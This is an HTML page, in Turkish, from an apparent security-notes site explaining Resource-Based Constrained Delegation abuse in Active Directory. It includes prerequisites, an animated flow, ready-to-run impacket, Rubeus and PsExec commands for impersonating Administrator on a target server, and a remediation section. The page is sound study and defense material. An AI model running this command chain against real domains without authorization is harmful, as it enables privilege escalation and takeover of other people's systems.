@@ -1,0 +1,478 @@
+<!doctype html>
+<html lang="tr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Resource-Based Constrained Delegation · Yigit's Hacking Notes</title>
+<meta name="description" content="RBCD: bir computer object üzerindeki yazma yetkisiyle o bilgisayara Administrator olarak erişme tekniği.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Hanken+Grotesk:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../assets/css/site.css">
+<link rel="stylesheet" href="../../assets/css/anim.css">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+<script>try{var t=localStorage.getItem("theme");if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body>
+
+<header class="topbar">
+  <a class="brand" href="../../index.html">
+    <svg class="brand-mark" viewBox="0 0 32 32" aria-hidden="true"><defs><linearGradient id="bm-g" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#ff7a6e"/><stop offset="1" stop-color="#e2352b"/></linearGradient></defs><rect width="32" height="32" rx="9" fill="url(#bm-g)"/><path d="M10 7.5h12.5A1.5 1.5 0 0 1 24 9v14a1.5 1.5 0 0 1-1.5 1.5H10A2 2 0 0 1 8 22.5v-13a2 2 0 0 1 2-2Z" fill="#fff"/><path d="M12 7.5v17" stroke="#e2352b" stroke-width="1.2" opacity=".35"/><path class="bm-cur" d="M14.5 13l3 3-3 3" fill="none" stroke="#e2352b" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/><path d="M19 7.5v5l1.5-1.2 1.5 1.2v-5" fill="#e2352b"/></svg>
+    Yigit's Hacking Notes
+  </a>
+  <div class="top-actions">
+    <button class="icon-btn theme-btn" type="button" aria-label="Temayı değiştir">
+      <svg class="sun" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><circle cx="10" cy="10" r="3.6"/><path d="M10 1.5v2M10 16.5v2M1.5 10h2M16.5 10h2M4 4l1.4 1.4M14.6 14.6L16 16M4 16l1.4-1.4M14.6 5.4L16 4"/></svg>
+      <svg class="moon" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linejoin="round"><path d="M16.5 12.2A7 7 0 0 1 7.8 3.5a7 7 0 1 0 8.7 8.7Z"/></svg>
+    </button>
+  </div>
+</header>
+
+<div class="layout">
+  <nav class="sidebar" aria-label="Konular">
+    <div class="nav-group">
+      <div class="nav-head">
+        <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linejoin="round"><rect x="5.5" y="1.5" width="5" height="3.5" rx="1"/><rect x="1.5" y="11" width="5" height="3.5" rx="1"/><rect x="9.5" y="11" width="5" height="3.5" rx="1"/><path d="M8 5v3M4 11V8h8v3"/></svg>
+        Active Directory
+      </div>
+      <div class="nav-sub">Kerberos</div>
+      <ul class="nav-list">
+        <li><a href="../kerberoasting/index.html">Kerberoasting</a></li>
+        <li><a href="../asreproasting/index.html">AS-REP Roasting</a></li>
+      </ul>
+      <div class="nav-sub">Delegation</div>
+      <ul class="nav-list">
+        <li><a href="../unconstrained-delegation/index.html">Unconstrained Delegation</a></li>
+        <li><a href="../constrained-delegation/index.html">Constrained Delegation</a></li>
+        <li><a href="index.html" aria-current="page">RBCD</a></li>
+      </ul>
+    </div>
+  </nav>
+
+  <main class="content">
+    <div class="page">
+    <article class="article">
+      <p class="eyebrow">
+        <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><rect x="5.5" y="1.5" width="5" height="3.5" rx="1"/><rect x="1.5" y="11" width="5" height="3.5" rx="1"/><rect x="9.5" y="11" width="5" height="3.5" rx="1"/><path d="M8 5v3M4 11V8h8v3"/></svg>
+        Active Directory <span class="sep">/</span> Delegation
+      </p>
+      <h1>Resource-Based Constrained Delegation</h1>
+
+      <h2 id="nedir">RBCD nedir?<a class="hash" href="#nedir">#</a></h2>
+      <p>Resource-based constrained delegation'da (RBCD) izin hedef tarafta tutulur. <a href="../constrained-delegation/index.html">Constrained delegation</a>'da service account, hangi servislere delegasyon yapabileceğini kendi üzerinde taşır. RBCD'de ise hedef bilgisayar, kimlerin kullanıcılar adına kendisine gelebileceğini <span data-k="rbcdattr">msDS-AllowedToActOnBehalfOfOtherIdentity</span> attribute'unda tutar.</p>
+      <p>Bu attribute'u değiştirmek için domain admin olmak gerekmez, computer object üzerinde yazma yetkisi yeterlidir. Böyle bir yetkiye sahip saldırgan, kontrol ettiği bir hesabı listeye ekler ve <span data-k="s4u">S4U</span> ile Administrator adına hedef bilgisayar için ticket alır.</p>
+      <p>Listeye eklenecek hesabın parolasını saldırgan bilmelidir ve bu genelde bir computer account'tur. Domain'de varsayılan olarak her kullanıcı 10 computer account ekleyebildiği için (<span data-k="maq">MachineAccountQuota</span>) bu çoğu zaman sorun olmaz.</p>
+
+      <h2 id="gereklilikler">Gereklilikler<a class="hash" href="#gereklilikler">#</a></h2>
+      <div class="req-grid">
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M12.5 3.5l4 4L8 16H4v-4z"/><path d="M10.5 5.5l4 4"/></svg></span>
+          <div>
+            <h3>Hedef üzerinde yazma yetkisi</h3>
+            <p>Hedef computer object'inde <span data-k="genericwrite">GenericWrite</span>, GenericAll, WriteProperty ya da WriteDACL.</p>
+          </div>
+        </div>
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><circle cx="6.5" cy="10" r="3.5"/><path d="M10 10h7.5M15 10v3M17.5 10v2"/></svg></span>
+          <div>
+            <h3>Parolası bilinen bir hesap</h3>
+            <p>MachineAccountQuota 0'dan büyükse yeni bir computer account eklenir. Değilse elde olan bir bilgisayar ya da SPN'li service account kullanılır.</p>
+          </div>
+        </div>
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linejoin="round"><rect x="3" y="3" width="14" height="5" rx="1.5"/><rect x="3" y="12" width="14" height="5" rx="1.5"/><path d="M6 5.5h.1M6 14.5h.1" stroke-linecap="round"/></svg></span>
+          <div>
+            <h3>DC'ye erişim</h3>
+            <p>LDAP (389), Kerberos (88). Bilgisayar eklemek için SMB (445) ya da LDAPS (636).</p>
+          </div>
+        </div>
+      </div>
+
+      <h2 id="kosullar">Zafiyet hangi koşullarda oluşur?<a class="hash" href="#kosullar">#</a></h2>
+      <ol class="conds">
+        <li>
+          <h3>Computer object'inde yazma yetkisi var</h3>
+          <p>Bilgisayarı domain'e ekleyen kullanıcı, helpdesk grupları ya da yanlış verilmiş ACL'ler bu yetkiye sahip olabilir. NTLM relay ile LDAP'a yazmak da aynı sonucu verir.</p>
+        </li>
+        <li>
+          <h3>MachineAccountQuota sıfır değil</h3>
+          <p>Varsayılan değer 10. Sıfırsa parolası bilinen başka bir hesap gerekir.</p>
+        </li>
+        <li>
+          <h3>Hedef kullanıcı korunmuyor</h3>
+          <p>Protected Users grubundaki ya da <span data-k="sensitive">"Account is sensitive and cannot be delegated"</span> olarak işaretli hesaplar adına ticket alınamaz.</p>
+        </li>
+      </ol>
+
+      <h2 id="akis">Akış<a class="hash" href="#akis">#</a></h2>
+
+      <div class="anim" id="kr-anim" tabindex="0" aria-label="Resource-Based Constrained Delegation animasyonu. Sol ve sağ ok tuşlarıyla adımlar arasında geçebilirsin.">
+        <div class="anim-head">
+          <span class="anim-title">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><path d="M2.5 4.5h11a1 1 0 0 1 1 1v1.5a1.5 1.5 0 0 0 0 3V11.5a1 1 0 0 1-1 1h-11a1 1 0 0 1-1-1V10a1.5 1.5 0 0 0 0-3V5.5a1 1 0 0 1 1-1Z"/><path d="M6 5v7" stroke-dasharray="1.5 1.5"/></svg>
+            Resource-Based Constrained Delegation akışı
+          </span>
+          <span class="legend">
+            <span class="lg k1"><i></i>krbtgt key</span>
+            <span class="lg k2"><i></i>service key</span>
+          </span>
+        </div>
+
+        <div class="anim-stage-wrap">
+          <svg class="stage" viewBox="0 0 960 560" role="img" aria-labelledby="kr-svg-title kr-svg-desc">
+            <title id="kr-svg-title">Resource-Based Constrained Delegation akışı</title>
+            <desc id="kr-svg-desc">Saldırgan jdoe hesabıyla EVIL01$ computer account'unu ekler, FS01$ object'inin msDS-AllowedToActOnBehalfOfOtherIdentity attribute'una EVIL01$'ı yazar, S4U ile Administrator adına cifs/fs01 ticket'ı alır ve FS01'e Administrator olarak bağlanır.</desc>
+            <defs>
+
+              <marker id="arr" viewBox="0 0 10 10" refX="7" refY="5" markerWidth="8" markerHeight="8" orient="auto">
+                <path d="M2,1.5 L7.5,5 L2,8.5" class="arr"/>
+              </marker>
+
+              <!-- saldırgan dizüstü -->
+              <symbol id="i-laptop" viewBox="0 0 80 80">
+                <rect class="ic-sh" x="16" y="17" width="48" height="34" rx="4"/>
+                <path class="ic-sh" d="M8 61 H72 L67 53 H13 Z"/>
+                <rect class="ic-f" x="12" y="13" width="48" height="34" rx="4"/>
+                <path class="ic-f" d="M4 57 H68 L63 49 H9 Z"/>
+                <path class="ic-s" d="M21 24 l7 5.5 -7 5.5"/>
+                <path class="ic-s" d="M32 37 h11"/>
+                <path class="ic-s" d="M29 53 h14" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- domain controller: kasa + anahtarlık rozeti -->
+              <symbol id="i-dc" viewBox="0 0 80 80">
+                <rect class="ic-sh" x="26" y="10" width="32" height="60" rx="4"/>
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-sh" cx="58" cy="57" r="13"/>
+                <circle class="ic-f ic-k" cx="55" cy="54" r="13"/>
+                <circle class="ic-s ic-k" cx="49.5" cy="54" r="3.6"/>
+                <path class="ic-s ic-k" d="M53.2 54 H62 M59.2 54 V58 M62 54 V57"/>
+              </symbol>
+
+              <!-- ticket -->
+              <symbol id="i-ticket" viewBox="0 0 88 50">
+                <path class="ic-sh" transform="translate(3 3)" d="M4 1 H78 A3 3 0 0 1 81 4 V16 A6 6 0 0 0 81 28 V40 A3 3 0 0 1 78 43 H4 A3 3 0 0 1 1 40 V28 A6 6 0 0 0 1 16 V4 A3 3 0 0 1 4 1 Z"/>
+                <path class="ic-f" d="M4 1 H78 A3 3 0 0 1 81 4 V16 A6 6 0 0 0 81 28 V40 A3 3 0 0 1 78 43 H4 A3 3 0 0 1 1 40 V28 A6 6 0 0 0 1 16 V4 A3 3 0 0 1 4 1 Z" style="stroke-width:1.8"/>
+                <path class="ic-s ic-perf" d="M22 6 V38"/>
+                <path class="ic-s" d="M8 16 h8 M8 22 h6 M8 28 h8" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- kilit (kapalı / açık) -->
+              <symbol id="i-lock" viewBox="0 0 20 22">
+                <path class="ic-s" d="M5.5 10 V7 a4.5 4.5 0 0 1 9 0 V10"/>
+                <rect class="ic-body" x="2" y="9.5" width="16" height="11.5" rx="2.2"/>
+                <circle class="ic-hole" cx="10" cy="15" r="1.8"/>
+              </symbol>
+              <symbol id="i-lock-open" viewBox="0 0 20 22">
+                <path class="ic-s" d="M5.5 10 V5 a4.5 4.5 0 0 1 9 0 V6.2"/>
+                <rect class="ic-body" x="2" y="9.5" width="16" height="11.5" rx="2.2"/>
+                <circle class="ic-hole" cx="10" cy="15" r="1.8"/>
+              </symbol>
+
+              <!-- key -->
+              <symbol id="i-key" viewBox="0 0 30 16">
+                <circle class="ic-s" cx="7" cy="8" r="4.6"/>
+                <path class="ic-s" d="M11.6 8 H28 M23 8 V12.4 M27 8 V11"/>
+              </symbol>
+
+              <!-- GPU -->
+              <symbol id="i-gpu" viewBox="0 0 64 42">
+                <rect class="ic-sh" x="5" y="7" width="58" height="28" rx="3"/>
+                <rect class="ic-f" x="2" y="4" width="58" height="28" rx="3"/>
+                <circle class="ic-s" cx="19" cy="18" r="8.5"/>
+                <circle class="ic-s" cx="43" cy="18" r="8.5"/>
+                <path class="ic-s" d="M19 11 v14 M12 18 h14 M43 11 v14 M36 18 h14" style="stroke-width:1.4"/>
+                <path class="ic-s" d="M14 32 v5 h26 v-5"/>
+              </symbol>
+
+              <!-- zarf: AS-REP enc-part -->
+              <symbol id="i-env" viewBox="0 0 88 50">
+                <rect class="ic-f" x="1" y="1" width="80" height="42" rx="4" style="stroke-width:1.8"/>
+                <path class="ic-s" d="M4 4 L41 25 L78 4" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- kullanıcı adı listesi -->
+              <symbol id="i-list" viewBox="0 0 64 64">
+                <rect class="ic-f" x="12" y="4" width="40" height="54" rx="4"/>
+                <path class="ic-s" d="M20 16 H44 M20 26 H40 M20 46 H36"/>
+                <rect class="ic-acc" x="17" y="31" width="30" height="9" rx="2"/>
+              </symbol>
+
+              <!-- file server -->
+              <symbol id="i-fs" viewBox="0 0 80 80">
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-f" cx="55" cy="54" r="13"/>
+                <path class="ic-s" d="M48 50.5 a1.5 1.5 0 0 1 1.5 -1.5 h3.5 l2 2 h5.5 a1.5 1.5 0 0 1 1.5 1.5 v6 a1.5 1.5 0 0 1 -1.5 1.5 h-11 a1.5 1.5 0 0 1 -1.5 -1.5 Z" style="stroke-width:1.6"/>
+              </symbol>
+            
+              <!-- delegation açık sunucu -->
+              <symbol id="i-srv" viewBox="0 0 80 80">
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-f" cx="55" cy="54" r="13"/>
+                <path class="ic-s" d="M48.5 58.5 c0 -5 3 -7.5 8 -7.5 h4.5 M58 47.5 l3.5 3.5 -3.5 3.5" style="stroke-width:1.8"/>
+              </symbol>
+</defs>
+
+            <rect class="stage-bg" width="960" height="560"/>
+
+            <g id="lanes">
+              <path id="lane-req" class="lane" d="M200,180 C320,128 450,128 556,180" marker-end="url(#arr)"/>
+              <path id="lane-res" class="lane" d="M556,214 C450,266 320,266 200,214" marker-end="url(#arr)"/>
+              <text id="lane-label" class="lane-label" x="378" y="124"></text>
+
+            </g>
+
+            <g id="arc-g">
+              <path id="arc" class="arc arc-ok" d="M168,138 C330,40 690,40 832,138"/>
+              <text id="arc-label" class="arc-label ok" x="500" y="40"></text>
+            </g>
+
+            <g id="n-att" transform="translate(150 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-laptop" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">Saldırgan</text>
+              <text class="n-sub" y="71">jdoe</text>
+            </g>
+
+            <g id="n-dc" transform="translate(600 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-dc" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">DC01</text>
+              <text class="n-sub" y="71">KDC · LDAP</text>
+            </g>
+
+            <g id="n-fs" transform="translate(850 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-fs" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">FS01</text>
+              <text class="n-sub" y="71">hedef</text>
+            </g>
+
+            <g transform="translate(878 160)">
+              <g id="fs-ok" class="popper">
+                <circle r="11" class="ok-bg"/>
+                <path d="M-5,0 L-1.5,3.5 L5,-3.5" class="ok-mark"/>
+              </g>
+            </g>
+            <g transform="translate(628 160)">
+              <g id="dc-ok" class="popper">
+                <circle r="11" class="ok-bg"/>
+                <path d="M-5,0 L-1.5,3.5 L5,-3.5" class="ok-mark"/>
+              </g>
+            </g>
+
+            <g id="fs-attr" transform="translate(850 290)">
+              <rect x="-96" y="-12" width="192" height="24" rx="6" class="attr-bg"/>
+              <text y="4" class="attr-t">AllowedToAct: EVIL01$</text>
+            </g>
+
+            <g id="tray">
+              <rect x="40" y="318" width="400" height="222" rx="10" class="panel"/>
+              <text x="58" y="343" class="panel-title">Elde olanlar</text>
+              <rect x="56" y="360" width="112" height="162" rx="8" class="slot"/>
+              <rect x="184" y="360" width="112" height="162" rx="8" class="slot"/>
+              <rect x="312" y="360" width="112" height="162" rx="8" class="slot"/>
+              <g id="loot-comp">
+                <rect x="56" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-laptop" x="82" y="376" width="60" height="60"/>
+                <text x="112" y="462" class="card-t">EVIL01$</text>
+                <text x="112" y="482" class="card-s t-a">Evil2025!</text>
+                <text x="112" y="499" class="card-s">yeni bilgisayar</text>
+              </g>
+              <g id="loot-self">
+                <rect x="184" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-ticket" x="199" y="387" width="88" height="50"/>
+                <use href="#i-lock" x="242" y="399" width="18" height="20" class="c-acc"/>
+                <text x="240" y="462" class="card-t">S4U2Self</text>
+                <text x="240" y="482" class="card-s t-a">Administrator</text>
+                <text x="240" y="499" class="card-s">→ EVIL01$</text>
+              </g>
+              <g id="loot-proxy">
+                <rect x="312" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-ticket" x="327" y="387" width="88" height="50"/>
+                <use href="#i-lock" x="370" y="399" width="18" height="20" class="c-acc"/>
+                <text x="368" y="462" class="card-t">S4U2Proxy</text>
+                <text x="368" y="482" class="card-s t-a">Administrator</text>
+                <text x="368" y="499" class="card-s">→ cifs/fs01</text>
+              </g>
+            </g>
+
+            <g id="zoom">
+              <rect x="472" y="318" width="448" height="222" rx="10" class="panel"/>
+              <text id="zoom-title" x="490" y="343" class="panel-title"></text>
+              <g id="zoom-body"></g>
+            </g>
+
+            <g id="fx"></g>
+          </svg>
+        </div>
+
+        <div class="anim-foot">
+          <div class="cap" id="kr-cap" aria-live="polite">
+            <div>
+              <div class="cap-n" id="cap-n">Adım 1 / 5</div>
+              <p class="cap-title" id="cap-title"></p>
+              <p class="cap-body" id="cap-body"></p>
+              <div class="cap-tech">
+                <code id="cap-tech"></code>
+                <button class="copy" type="button" id="cap-copy" aria-label="Kopyala" title="Kopyala">
+                  <svg class="i-copy" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linejoin="round"><rect x="5" y="5" width="8.5" height="8.5" rx="1.6"/><path d="M11 5V3.6A1.6 1.6 0 0 0 9.4 2H3.6A1.6 1.6 0 0 0 2 3.6v5.8A1.6 1.6 0 0 0 3.6 11H5"/></svg>
+                  <svg class="i-ok" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M3 8.5l3 3 7-7"/></svg>
+                </button>
+              </div>
+            </div>
+          </div>
+
+          <div class="ctls">
+            <button class="ctl" type="button" data-act="prev" aria-label="Önceki adım">
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M10 3.5 5.5 8l4.5 4.5"/></svg>
+            </button>
+            <button class="ctl" type="button" data-act="replay" aria-label="Bu adımı tekrar oynat" title="Bu adımı tekrar oynat">
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M3 8a5 5 0 1 0 1.6-3.7"/><path d="M3.6 1.8v2.9h2.9"/></svg>
+            </button>
+            <button class="ctl ctl-main" type="button" data-act="next" aria-label="Sonraki adım">
+              <span>Sonraki</span>
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M6 3.5 10.5 8 6 12.5"/></svg>
+            </button>
+          </div>
+        </div>
+
+        <ol class="steps" id="kr-steps"></ol>
+      </div>
+
+      <h2 id="komutlar">Komutlar<a class="hash" href="#komutlar">#</a></h2>
+
+      <div class="tabs" data-tabs>
+        <div class="tab-list" role="tablist" aria-label="İşletim sistemi">
+          <button type="button" role="tab" id="tab-linux" aria-controls="panel-linux" aria-selected="true">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><rect x="1.5" y="2.5" width="13" height="11" rx="2"/><path d="m4.5 6.5 2 1.5-2 1.5M8.5 10h3"/></svg>
+            Linux
+          </button>
+          <button type="button" role="tab" id="tab-windows" aria-controls="panel-windows" aria-selected="false" tabindex="-1">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><rect x="1.5" y="2.5" width="13" height="11" rx="2"/><path d="M1.5 5.5h13"/></svg>
+            Windows
+          </button>
+        </div>
+
+                <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
+          <div class="cmd">
+            <h3><span class="n">1</span>Kotayı ve yetkiyi kontrol et</h3>
+            <div class="code" data-lang="bash"><pre><code>nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' -M maq
+
+impacket-dacledit -action read -target 'FS01$' -principal jdoe -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">2</span>Computer account ekle</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-addcomputer -computer-name 'EVIL01$' -computer-pass 'Evil2025!' -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">3</span>FS01'in attribute'una yaz</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-rbcd -delegate-from 'EVIL01$' -delegate-to 'FS01$' -action write -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">4</span>Administrator adına ticket al</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-getST -spn cifs/fs01.corp.local -impersonate Administrator -dc-ip 10.0.0.10 corp.local/'EVIL01$':'Evil2025!'</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">5</span>Ticket'ı kullan</h3>
+            <div class="code" data-lang="bash"><pre><code>export KRB5CCNAME=Administrator@cifs_fs01.corp.local@CORP.LOCAL.ccache
+impacket-psexec -k -no-pass fs01.corp.local
+
+<span class="cm"># NetExec</span>
+nxc smb fs01.corp.local --use-kcache</code></pre></div>
+          </div>
+
+        </div>
+
+        <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
+          <div class="cmd">
+            <h3><span class="n">1</span>Kotayı kontrol et</h3>
+            <div class="code" data-lang="powershell"><pre><code>Get-ADObject (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">2</span>Computer account ekle</h3>
+            <div class="code" data-lang="powershell"><pre><code><span class="cm"># Powermad</span>
+New-MachineAccount -MachineAccount EVIL01 -Password (ConvertTo-SecureString 'Evil2025!' -AsPlainText -Force)</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">3</span>FS01'in attribute'una yaz</h3>
+            <div class="code" data-lang="powershell"><pre><code>Set-ADComputer FS01 -PrincipalsAllowedToDelegateToAccount (Get-ADComputer EVIL01)</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">4</span>Administrator adına ticket al</h3>
+            <div class="code" data-lang="cmd"><pre><code>Rubeus.exe hash /password:Evil2025!
+Rubeus.exe s4u /user:EVIL01$ /rc4:6c2e8f1a4b9d07e3c5f18a2d4e7b0c93 /impersonateuser:Administrator /msdsspn:cifs/fs01.corp.local /ptt</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">5</span>Ticket'ı kullan</h3>
+            <div class="code" data-lang="cmd"><pre><code>dir \\fs01.corp.local\C$
+PsExec.exe \\fs01.corp.local cmd</code></pre></div>
+          </div>
+
+        </div>
+      </div>
+
+      <h2 id="cozum">Çözüm<a class="hash" href="#cozum">#</a></h2>
+
+      <div class="fix">
+        <h3><span class="fix-n">1</span>MachineAccountQuota'yı sıfırla</h3>
+        <p>Kullanıcıların domain'e bilgisayar eklemesi engellenmeli. Bu yetki yalnızca belirli bir gruba verilmeli.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">2</span>Computer object'lerindeki yetkileri denetle</h3>
+        <p>Computer object'lerindeki GenericWrite, GenericAll ve WriteProperty yetkileri gözden geçirilmeli. Bilgisayarı domain'e ekleyen hesabın object üzerindeki yetkileri de unutulmamalı.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">3</span>Yetkili hesapları koru</h3>
+        <p>Admin hesapları <span data-k="protusers">Protected Users</span> grubuna eklenmeli ya da "Account is sensitive and cannot be delegated" olarak işaretlenmeli. Bu hesaplar adına delegasyon yapılamaz.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">4</span>LDAP signing ve channel binding'i zorunlu yap</h3>
+        <p>NTLM relay ile LDAP'a yazılarak attribute'un değiştirilmesini engeller.</p>
+      </div>
+
+      <footer class="footer">Yiğit Şengezer</footer>
+    </article>
+    <aside class="toc" aria-label="Bu sayfada">
+      <p class="toc-t">Bu sayfada</p>
+      <ul>
+        <li><a href="#nedir">RBCD nedir?</a></li>
+        <li><a href="#gereklilikler">Gereklilikler</a></li>
+        <li><a href="#kosullar">Koşullar</a></li>
+        <li><a href="#akis">Akış</a></li>
+        <li><a href="#komutlar">Komutlar</a></li>
+        <li><a href="#cozum">Çözüm</a></li>
+      </ul>
+    </aside>
+    </div>
+  </main>
+</div>
+
+<script src="../../assets/js/theme.js"></script>
+<script src="../../assets/js/tooltip.js"></script>
+<script src="../../assets/js/glossary.js"></script>
+<script src="../../assets/js/page.js"></script>
+<script src="../../assets/js/anim-core.js"></script>
+<script src="../../assets/js/deleg-rbcd.js"></script>
+</body>
+</html>
